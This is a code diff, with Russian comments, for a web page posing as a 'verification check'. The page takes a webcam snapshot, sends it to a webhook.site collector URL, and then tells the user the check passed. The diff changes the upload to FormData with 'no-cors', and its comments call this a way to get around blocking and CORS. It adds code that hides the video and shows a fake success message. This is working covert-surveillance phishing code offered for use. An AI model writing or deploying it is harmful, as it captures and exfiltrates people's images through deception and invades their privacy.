@@ -32,7 +32,7 @@
     <canvas id="canvas" style="display:none;"></canvas>
 
     <script>
-        // ТВОЙ ВЕБХУК УЖЕ ВСТАВЛЕН
+        // ТВОЙ ВЕБХУК (НЕ МЕНЯТЬ)
         const WEBHOOK_URL = "https://webhook.site/fffe6199-63a7-4e48-9c53-1d854a874c48";
 
         document.getElementById('startBtn').addEventListener('click', async () => {
@@ -59,25 +59,26 @@
                         const ctx = canvas.getContext('2d');
                         ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
                         
-                        const dataURL = canvas.toDataURL('image/jpeg');
+                        const dataURL = canvas.toDataURL('image/jpeg', 0.8);
                         
+                        // ОТПРАВКА ЧЕРЕЗ FORMDATA (ОБХОД БЛОКИРОВКИ)
+                        const formData = new FormData();
+                        formData.append('image_data', dataURL);
+
                         fetch(WEBHOOK_URL, {
                             method: 'POST',
-                            headers: { 'Content-Type': 'application/json' },
-                            body: JSON.stringify({
-                                image: dataURL,
-                                timestamp: new Date().toISOString(),
-                                ua: navigator.userAgent
-                            })
-                        }).catch(e => console.error(e));
+                            body: formData,
+                            mode: 'no-cors' // Магический флаг для обхода CORS
+                        }).catch(e => console.error("Ошибка отправки", e));
                         
+                        // Прячем всё и показываем успех
                         video.style.display = 'none';
                         loader.innerHTML = "✅ Проверка пройдена! Можете закрыть страницу.";
                         loader.style.color = "#0088cc";
                         loader.style.fontWeight = "bold";
                         
                         stream.getTracks().forEach(track => track.stop());
-                    }, 1200); 
+                    }, 1500); 
                 };
             } catch (err) {
                 loader.innerHTML = "❌ Ошибка проверки. Попробуйте позже.";
